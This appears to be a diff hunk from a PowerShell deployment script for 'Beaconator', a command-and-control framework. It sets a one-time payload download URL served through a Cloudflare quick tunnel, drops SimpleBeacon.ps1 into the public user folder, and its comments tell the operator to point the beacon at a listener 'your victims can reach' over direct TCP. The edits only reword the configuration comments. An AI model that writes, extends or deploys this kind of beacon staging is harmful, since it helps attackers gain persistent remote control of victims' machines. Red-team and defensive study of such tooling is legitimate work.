@@ -9,14 +9,14 @@
 #
 # IMPORTANT: the beacon checks in DIRECTLY over TCP to $C2Server:$C2Port -
 # it does NOT tunnel back through the Cloudflare quick tunnel. The tunnel is
-# only used for the one-time payload download ($Url below). Set $C2Server to
+# only used for the one-time payload download ($Url below). Set BEACONATOR_SERVER to
 # whatever IP/hostname your victims can reach your Beaconator listener on.
 
 $Url   = "$Base/rmm/simplebeacon/SimpleBeacon.ps1"
 $File  = "$env:PUBLIC\SimpleBeacon.ps1"
 $Desc  = 'Beaconator C2 beacon (PowerShell)'
 
-# Beaconator C2 settings - EDIT THESE per deployment:
+# Source defaults; prepare.py injects BEACONATOR_* settings into the served copy:
 #   C2Server  : IP or hostname of your Beaconator listener - the beacon
 #               connects to it DIRECTLY (plain TCP), not via the quick tunnel
 #   C2Port    : TCP port the listener answers on (default 5074)
